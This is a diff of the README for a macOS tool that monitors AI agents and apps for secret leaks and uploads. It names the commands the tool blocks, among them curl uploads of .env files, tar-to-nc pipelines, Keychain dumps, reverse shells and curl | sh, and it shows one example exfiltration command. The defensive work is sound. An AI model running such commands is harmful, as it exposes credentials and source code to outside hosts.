@@ -1,159 +1,131 @@
 <div align="center">
 
-# 🛡️ Anti-AI Scam
+# Anti-AI Scam
 
-### Your AI agent works for you. Anti-AI Scam makes sure it stays that way.
+**Local macOS firewall and runtime guardian for AI desktop apps and coding agents.**
 
-**A local firewall for AI desktop apps and coding agents on macOS.**
-It catches secret leaks, silent uploads, and telemetry beacons, pauses the agent, and leaves the decision to you.
+*No silent exfiltration. No blind trust.*
 
 [![CI](https://github.com/imMamdouhaboammar/anti-ai-scam/actions/workflows/ci.yml/badge.svg)](https://github.com/imMamdouhaboammar/anti-ai-scam/actions/workflows/ci.yml)
-[![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](LICENSE)
-[![Platform: macOS 14+](https://img.shields.io/badge/Platform-macOS%2014%2B-black.svg)](#quick-start)
-[![Rust](https://img.shields.io/badge/Core-Rust-orange.svg)](#architecture)
-[![SwiftUI](https://img.shields.io/badge/UI-SwiftUI-blue.svg)](#architecture)
+[![License: MIT](https://img.shields.io/badge/License-MIT-111111.svg)](LICENSE)
+[![Platform: macOS 14+](https://img.shields.io/badge/macOS-14%2B-111111.svg)](#requirements)
+[![Core: Rust](https://img.shields.io/badge/Core-Rust-111111.svg)](#architecture)
+[![UI: SwiftUI](https://img.shields.io/badge/UI-SwiftUI-111111.svg)](#architecture)
 
-`Rust core` · `Native SwiftUI` · `100% on-device` · `No account, no cloud, no telemetry`
+[Quick Start](#quick-start) · [How It Works](#how-it-works) · [Capabilities](#capabilities) · [CLI Reference](#cli-reference) · [Security Model](#security-model)
 
 </div>
 
 ---
 
-## Why this exists
+AI coding agents and desktop apps run with broad local privileges: read access to source repositories, shell execution, environment variables, SSH keys, and persistent outbound connections. When an agent starts uploading unexpected payloads or contacting analytics endpoints in the background, developers typically have zero visibility and no way to intervene before data leaves the machine.
 
-Your AI coding agent has read access to your repo, your shell, your `.env`, and your `~/.ssh`. It also has an open network connection to a vendor's servers.
-
-Most of the time that's fine. But when your bandwidth suddenly spikes during a session on proprietary code, you have no way to answer the obvious questions:
-
-- **What** is being uploaded right now?
-- **Who** is doing it: the agent, a helper process, or an analytics SDK?
-- **Where** is it going: model inference, or a telemetry endpoint you never agreed to?
-
-**Anti-AI Scam** answers those questions and lets you act on them **before** the data leaves your machine.
+**Anti-AI Scam** monitors AI processes, tool calls, and outbound traffic locally on macOS. When anomalous behavior is detected, it pauses the action, surfaces a redacted incident report with an on-device risk score, and waits for your explicit decision: **Block**, **Block & Kill**, **Allow Once**, or **Always Allow**.
 
 ---
 
-## What happens when something looks wrong
+## How It Works
 
 ```mermaid
 flowchart LR
-    A["AI agent / desktop app"] -->|"tool call, shell command, network traffic"| B["Anti-AI Scam"]
-    B --> C{"Suspicious?"}
-    C -->|"No"| D["Runs normally"]
-    C -->|"Yes"| E["Agent paused"]
-    E --> F["Popup: what, who, where, AI risk score"]
+    A["AI agent or desktop app"] -->|"tool call / shell command / traffic"| B["Anti-AI Scam"]
+    B --> C{"Anomaly detected?"}
+    C -->|"No"| D["Proceed normally"]
+    C -->|"Yes"| E["Pause action / SIGSTOP process"]
+    E --> F["Native popup + AI risk score"]
     F -->|"Allow Once / Always Allow"| D
-    F -->|"Block"| G["Action denied"]
-    F -->|"Block & Kill"| H["Process terminated"]
+    F -->|"Block"| G["Deny action (exit 2 / HTTP 403)"]
+    F -->|"Block & Kill"| H["Terminate process (SIGTERM)"]
 ```
 
-A floating native panel shows:
+Every alert displays:
 
 | Field | Example |
 |---|---|
-| **Agent** | `Claude (PID 48211) · hook:claude` |
-| **Action** | `Network Exfiltration via curl/wget upload` |
-| **Target** | `curl -X POST https://… --data-binary @.env` |
-| **Evidence** | `match=sk-ant...3456` (secrets are always redacted) |
-| **AI Threat Analysis** | `Source Code Exfiltration · 94/100 · Suggested: Block & Kill` |
-
-You choose **Block & Kill**, **Block**, **Allow Once**, or **Always Allow**. The incident is logged either way.
+| **Source** | `Claude (PID 48211) / hook:claude` |
+| **Finding** | `Network Exfiltration via curl/wget upload` |
+| **Target** | `curl -X POST https://example.invalid --data-binary @.env` |
+| **Evidence** | `match=sk-ant...3456` (credentials are always redacted) |
+| **AI Risk Assessment** | `Source Code Exfiltration — 94/100 — Recommended: Block & Kill` |
 
 ---
 
-## Three layers of defense
+## Capabilities
 
-### 1. Agent hooks: stop it before it runs
-Intercepts tool calls **before execution** for agents with pre-execution hooks (Claude Code `PreToolUse`, zsh `preexec`, or any agent that can pipe JSON to a command).
+### Pre-Execution Hooks
+Intercepts tool calls before execution for agents supporting pre-execution hooks (Claude Code `PreToolUse`, `zsh` `preexec`, or any harness piping JSON to stdin).
 
-```bash
-anti-ai-scam install-hooks          # wires Claude Code + prints the zsh snippet
-```
+- **Credential exposure**: Detects API keys and secrets in commands and file writes (Anthropic, OpenAI, AWS, GitHub, Stripe, Google, Slack, private key blocks, database connection strings).
+- **Sensitive file access**: Flags reads targeting `~/.ssh`, `~/.aws`, `~/.gnupg`, `~/.kube`, `.env*`, `.npmrc`, `.pypirc`, `.netrc`, `.git-credentials`, macOS Keychain, and service-account files.
+- **Exfiltration commands**: Blocks `curl`/`wget` uploads, `tar | nc` pipelines, `scp`/`rsync`/`sftp` transfers, Keychain dumps, reverse shells, `curl | sh`, and system fingerprinting (`system_profiler`, `ioreg -l`).
+- **Deterministic blocking**: Returns exit code `2` on block so host agents halt the tool call immediately.
 
-Flags:
-- `curl` / `wget` uploads, `tar | nc` pipelines, `scp` / `rsync` to remote hosts
-- macOS Keychain dumps (`security find-generic-password`, `dump-keychain`)
-- Reads of `~/.ssh`, `~/.aws`, `~/.kube`, `.env*`, `.npmrc`, `.git-credentials`, service-account keys
-- API keys in file writes or commands: Anthropic, OpenAI, AWS, GitHub, Stripe, Google, Slack, private keys, DB connection strings
-- System fingerprinting (`system_profiler`, `ioreg -l`), reverse shells, `curl | sh`
+### Local HTTP/HTTPS Inspection Proxy
+A lightweight proxy for CLI tools and Electron apps honoring `HTTP_PROXY` / `HTTPS_PROXY`.
 
-### 2. Network proxy: watch what leaves
-A local HTTP/HTTPS `CONNECT` proxy for any tool that respects `HTTP_PROXY` / `HTTPS_PROXY`.
+- **Pre-tunnel domain filtering**: Drops connections to blocked telemetry and analytics hosts (`statsig.anthropic.com`, `telemetry.cursor.sh`, `metrics.cursor.sh`, `sentry.io`, `segment.io`, `mixpanel.com`, `amplitude.com`, `posthog.com`, `datadoghq.com`) before TLS negotiation completes.
+- **Payload secret scanning**: Inspects outbound plain-HTTP requests and returns `403 Forbidden` when credentials are detected.
+- **Per-tunnel upload metering**: Tracks outbound bytes in real time across HTTPS `CONNECT` tunnels and interrupts streams exceeding configured thresholds.
 
-```bash
-anti-ai-scam proxy --listen 127.0.0.1:8899
-export HTTPS_PROXY=http://127.0.0.1:8899
-```
+### Background Process Guardian
+A low-overhead macOS daemon monitoring desktop AI applications (`claude`, `cursor`, `windsurf`, `codex`, `copilot`, `aider`, `cline`, `antigravity`, `chatgpt`, `ollama`, and custom signatures).
 
-- Blocks telemetry and analytics hosts **before the TLS tunnel opens**
-- Scans plain-HTTP request bodies for secrets
-- Meters upload volume **per HTTPS tunnel**. When an upload crosses your threshold, the stream pauses until you decide.
+- **Upload-spike detection**: Samples per-process outbound bytes via `nettop` and flags spikes exceeding both absolute byte thresholds and rolling EMA baseline multipliers.
+- **Socket and file auditing**: Correlates open remote hosts and sensitive file descriptors via `lsof`.
+- **Process suspension**: Freezes offending processes (`SIGSTOP`) while awaiting user review, then resumes (`SIGCONT`) or terminates (`SIGTERM`).
+- **Clean lifecycle**: Handles `SIGINT` and `SIGTERM` gracefully and manages `daemon.pid`.
 
-### 3. System daemon: catch the apps that don't ask
-A background monitor for AI desktop apps (Claude, Cursor, Windsurf, Codex, Copilot, ChatGPT, Antigravity, Ollama, and any name you add).
+### On-Device AI Threat Analysis
+Scores every incident locally before rendering the alert popup.
 
-```bash
-anti-ai-scam-daemon
-```
-
-- Tracks per-process upload rates and flags spikes against each app's own rolling baseline
-- Detects connections to blocked telemetry hosts and open handles on sensitive files
-- **Freezes** the offending process (`SIGSTOP`) while you review, then resumes or terminates it
+- **Tier 1 — Deterministic Heuristic Engine (always enabled)**: Computes Shannon entropy to catch unknown secrets, detects evasion techniques (`base64 -d | sh`, inline scripting network calls, DNS tunneling, `eval` indirection, path traversal), assigns a `0–100` risk score, classifies intent (`Credential Theft`, `Source Code Exfiltration`, `Telemetry Beaconing`, `System Reconnaissance`, `Obfuscated Execution`), and recommends an action.
+- **Tier 2 — Local LLM Enrichment (optional)**: Integrates with a local [Ollama](https://ollama.com) instance (`http://127.0.0.1:11434`) using only redacted incident metadata, with bounded timeouts and automatic fallback to Tier 1.
 
 ---
 
-## On-device AI threat analysis
+## Requirements
 
-Every incident is scored by a local analyzer **before** you see it. Nothing is sent anywhere to produce the score.
-
-**Tier 1: instant heuristic engine (default, always on)**
-- **Shannon-entropy detection** for secrets that don't match any known key format
-- **Evasion detection**: `base64 -d | sh`, inline `python -c` / `node -e` network calls, DNS tunneling, `eval` indirection, path traversal toward credentials
-- **Risk score 0–100**, an **intent classification** (Credential Theft · Source Code Exfiltration · Telemetry Beaconing · System Reconnaissance · Obfuscated Execution), and a **recommended action**
-
-**Tier 2: local LLM enrichment (optional)**
-Point it at your own [Ollama](https://ollama.com) instance for a second opinion written in plain English. It only receives the redacted incident summary, times out quickly, and falls back to Tier 1 if Ollama isn't running.
-
-```toml
-# ~/.config/anti-ai-scam/policy.toml
-[ai]
-ollama_enabled = true
-ollama_endpoint = "http://127.0.0.1:11434"
-ollama_model = "llama3.2:3b"
-ollama_timeout_ms = 2500
-```
+- macOS 14.0 or later
+- Rust stable toolchain (`rustc`, `cargo`, `clippy`)
+- Swift 6 (Xcode or Command Line Tools)
 
 ---
 
-## Quick start
-
-**Requirements:** macOS 14+, Rust toolchain, Swift 6 (Xcode or Command Line Tools).
+## Quick Start
 
 ```bash
-git clone https://github.com/imMamdouhaboammar/anti-ai-scam.git && cd anti-ai-scam
+git clone https://github.com/imMamdouhaboammar/anti-ai-scam.git
+cd anti-ai-scam
 
-# Build everything and package "dist/Anti-AI Scam.app"
+# Build release binaries and package "dist/Anti-AI Scam.app"
 ./scripts/package-app.sh
 
-# Create the default policy
+# Initialize default policy and state directories
 ./target/release/anti-ai-scam init
 
-# Launch the menu bar app
+# Launch the menu bar application
 open "dist/Anti-AI Scam.app"
 
-# See the popup in action
+# Verify the alert pipeline end-to-end
 ./target/release/anti-ai-scam test-alert
 ```
 
-Then enable the layers you want:
+Enable the enforcement layers:
 
 ```bash
-./target/release/anti-ai-scam install-hooks                 # agent hooks
-./target/release/anti-ai-scam proxy &                       # network proxy
-./target/release/anti-ai-scam-daemon &                      # desktop app monitor
+# 1. Install Claude Code PreToolUse hook and print the optional zsh preexec hook
+./target/release/anti-ai-scam install-hooks
+
+# 2. Start the local inspection proxy
+./target/release/anti-ai-scam proxy --listen 127.0.0.1:8899 &
+export HTTP_PROXY=http://127.0.0.1:8899
+export HTTPS_PROXY=http://127.0.0.1:8899
+
+# 3. Start the background daemon
+./target/release/anti-ai-scam-daemon &
 ```
 
-Run the daemon at login:
+Run the daemon automatically at login via `launchd`:
 
 ```bash
 ./target/release/anti-ai-scam launch-agent \
@@ -164,52 +136,47 @@ launchctl load ~/Library/LaunchAgents/com.anti-ai-scam.daemon.plist
 
 ---
 
-## CLI reference
+## CLI Reference
 
-| Command | Purpose |
+| Command | Description |
 |---|---|
 | `anti-ai-scam init` | Create `~/.config/anti-ai-scam/policy.toml` and `~/.anti-ai-scam/` |
-| `anti-ai-scam hook <agent>` | Inspect a tool call from stdin (or `--command` / `--file`). Exits `2` to block. |
-| `anti-ai-scam install-hooks` | Install the Claude Code `PreToolUse` hook and print the zsh hook |
-| `anti-ai-scam proxy [--listen ADDR]` | Run the local inspection proxy |
-| `anti-ai-scam status` | Protection state, UI connection, rule and incident counts |
-| `anti-ai-scam report [--limit N]` | Incident history with AI risk scores and your decisions |
-| `anti-ai-scam rules list \| revoke <fp> \| clear` | Manage saved Always Allow / Block decisions |
-| `anti-ai-scam launch-agent --daemon-bin PATH` | Print a `launchd` plist for the daemon |
-| `anti-ai-scam test-alert` | Fire a simulated exfiltration alert |
+| `anti-ai-scam hook <agent>` | Inspect a tool call from stdin (or `--command` / `--file`); exits `2` when blocked |
+| `anti-ai-scam install-hooks` | Install Claude Code `PreToolUse` hook and print the `zsh` hook snippet |
+| `anti-ai-scam proxy [--listen ADDR]` | Start the local HTTP/HTTPS `CONNECT` inspection proxy |
+| `anti-ai-scam status` | Show UI socket status, policy path, rule count, and recent events |
+| `anti-ai-scam report [--limit N]` | Display incident history with AI risk scores and recorded decisions |
+| `anti-ai-scam rules list` | List persisted `AlwaysAllow` / `Block` rules |
+| `anti-ai-scam rules revoke <fp>` | Remove a saved rule by fingerprint |
+| `anti-ai-scam rules clear` | Delete all persisted rules |
+| `anti-ai-scam launch-agent --daemon-bin PATH` | Emit a `launchd` plist for `anti-ai-scam-daemon` |
+| `anti-ai-scam test-alert` | Trigger a simulated exfiltration alert |
 
-Every command accepts `--json` for scripting and `--policy <path>` for a custom policy.
+All commands accept `--json` for structured output and `--policy <path>` to override the policy file.
 
 ---
 
-## Make it yours
+## Configuration
 
-Everything lives in one readable file: `~/.config/anti-ai-scam/policy.toml`.
+Policy rules live in `~/.config/anti-ai-scam/policy.toml`:
 
 ```toml
 upload_spike_bytes = 2097152        # 2 MiB per window triggers review
-upload_spike_multiplier = 4.0       # ...when also 4x above the app's baseline
+upload_spike_multiplier = 4.0       # ...when also 4x above rolling baseline
 poll_interval_ms = 2000
 freeze_on_alert = true
 
-watched_agents  = ["claude", "cursor", "windsurf", "codex", "copilot"]
-blocked_domains = ["statsig.anthropic.com", "sentry.io", "segment.io", "mixpanel.com"]
-sensitive_paths = ["/.ssh/", "/.aws/", "/.env", "id_ed25519", "credentials.json"]
+watched_agents  = ["claude", "cursor", "windsurf", "codex", "copilot", "aider", "cline", "antigravity", "chatgpt", "ollama"]
+blocked_domains = ["statsig.anthropic.com", "sentry.io", "segment.io", "mixpanel.com", "telemetry.cursor.sh"]
+allowed_domains = ["api.anthropic.com", "api.openai.com", "generativelanguage.googleapis.com", "github.com"]
+sensitive_paths = ["/.ssh/", "/.aws/", "/.gnupg/", "/.kube/", "/.env", "id_rsa", "id_ed25519", "credentials.json"]
+
+[ai]
+ollama_enabled = false
+ollama_endpoint = "http://127.0.0.1:11434"
+ollama_model = "llama3.2:3b"
+ollama_timeout_ms = 2500
 ```
-
----
-
-## Trust model
-
-A security tool that phones home would defeat its own purpose. Anti-AI Scam:
-
-- **Never makes outbound network calls of its own.** The only optional connection is to the Ollama endpoint *you* configure, which defaults to localhost.
-- **Redacts every secret** before it is logged, displayed, or sent to the local LLM.
-- **Locks its state**: `~/.anti-ai-scam/` is `0700` and the UI socket is `0600`, so other processes can't forge an "Allow".
-- **Fails closed**: if no UI is reachable and the session is non-interactive, the action is blocked.
-- **Keeps an append-only audit log** at `~/.anti-ai-scam/incidents.jsonl`.
-
-See [SECURITY.md](SECURITY.md) for reporting vulnerabilities.
 
 ---
 
@@ -219,51 +186,61 @@ See [SECURITY.md](SECURITY.md) for reporting vulnerabilities.
 flowchart TB
     subgraph CORE ["anti-ai-scam-core (Rust)"]
         DET["Detectors: secrets, paths, commands, upload spikes"]
-        AI["Local AI analyzer: entropy, evasion, risk score"]
-        POL["Policy (TOML)"]
-        STO["Incident log + rulebook"]
-        IPC["Unix socket IPC"]
+        AI["Local AI analyzer: entropy, evasion, risk scoring"]
+        POL["TOML policy loader"]
+        STO["Append-only JSONL log + rulebook"]
+        IPC["Unix socket IPC (0600)"]
     end
-    CLI["anti-ai-scam CLI: hooks, proxy, reports"] --> CORE
-    DAE["anti-ai-scam-daemon: nettop + lsof, SIGSTOP/SIGCONT"] --> CORE
-    IPC <-->|"~/.anti-ai-scam/ui.sock"| APP["Anti-AI Scam.app (SwiftUI): menu bar + alert panel"]
-    IPC -.->|"fallback"| OSA["Native macOS dialog"]
+    CLI["anti-ai-scam CLI: hooks, proxy, rules, reports"] --> CORE
+    DAE["anti-ai-scam-daemon: nettop, lsof, SIGSTOP/SIGCONT"] --> CORE
+    IPC <-->|"~/.anti-ai-scam/ui.sock"| APP["Anti-AI Scam.app (SwiftUI)"]
+    IPC -.->|"fallback"| OSA["Native macOS dialog (osascript)"]
 ```
 
-| Component | Stack | Size (release) |
+| Artifact | Stack | Release Size |
 |---|---|---|
 | `anti-ai-scam` | Rust | ~3.8 MB |
 | `anti-ai-scam-daemon` | Rust | ~3.4 MB |
-| `Anti-AI Scam.app` | Swift 6 / SwiftUI | ~470 KB |
+| `AntiAIScamApp` | Swift 6 / SwiftUI | ~472 KB |
 
 ---
 
-## Known limitations
+## Security Model
 
-Know where the coverage ends:
+- **Zero telemetry**: Anti-AI Scam makes no outbound network requests of its own. Optional LLM enrichment connects exclusively to the endpoint you configure (defaulting to `127.0.0.1:11434`).
+- **Secret redaction**: Matched credentials are redacted before logging, displaying, or passing to the local LLM.
+- **Permission isolation**: `~/.anti-ai-scam/` is created with mode `0700` and `ui.sock` with mode `0600` to prevent unauthorized local processes from forging approvals.
+- **Fail-closed defaults**: When no UI is reachable in non-interactive mode (`ANTI_AI_SCAM_NONINTERACTIVE=1`), suspicious actions are blocked.
+- **Auditability**: Every incident and user decision is appended to `~/.anti-ai-scam/incidents.jsonl`.
 
-- **HTTPS payloads are not decrypted.** The proxy sees the destination host and upload volume, not the encrypted contents. There is no MITM certificate.
-- **The proxy only sees traffic routed through it.** Apps that ignore `HTTP_PROXY` are covered only by the daemon.
-- **The daemon polls** `nettop` and `lsof` every couple of seconds. A very short burst can finish before it is seen. It does not yet use Apple's Endpoint Security or Network Extension frameworks.
-- **Hooks require agent support.** Agents without a pre-execution hook can't be stopped before a command runs.
-- **The app bundle is unsigned.** Gatekeeper will ask for confirmation on first launch.
+See [SECURITY.md](SECURITY.md) for vulnerability reporting guidelines.
+
+---
+
+## Limitations
+
+- **No TLS decryption**: The proxy inspects destination hostnames and encrypted upload volume, not decrypted HTTPS payloads. No root MITM certificate is installed.
+- **Proxy opt-in**: Applications that ignore `HTTP_PROXY` / `HTTPS_PROXY` are monitored only by the background daemon.
+- **Polling interval**: `anti-ai-scam-daemon` polls `nettop` and `lsof` on an interval (default `2000ms`), so extremely short bursts may complete between polls. Kernel-level Endpoint Security and Network Extension support are not yet implemented.
+- **Hook dependency**: Pre-execution blocking requires the target agent to support command hooks.
+- **Unsigned app bundle**: `dist/Anti-AI Scam.app` is unsigned; Gatekeeper prompts on first launch.
 
 ---
 
 ## Development
 
 ```bash
-cargo test --workspace                                   # unit + end-to-end tests
-cargo clippy --workspace --all-targets -- -D warnings    # zero-warning lint gate
-(cd macos/AntiAIScamApp && swift build)                   # SwiftUI app
+cargo test --workspace
+cargo clippy --workspace --all-targets -- -D warnings
+(cd macos/AntiAIScamApp && swift build -c release)
 ```
+
+End-to-end integration tests cover the hook gate (benign pass-through, exfiltration block, `Allow Once` override), the inspection proxy (`CONNECT` telemetry block, secret-in-body block, benign forwarding), and Unix socket IPC decision round trips.
 
 See [CONTRIBUTING.md](CONTRIBUTING.md) and [CHANGELOG.md](CHANGELOG.md).
 
 ---
 
-<div align="center">
+## License
 
-**MIT License** · Built for developers who want AI agents to work for them, not report on them.
-
-</div>
+Released under the [MIT License](LICENSE).
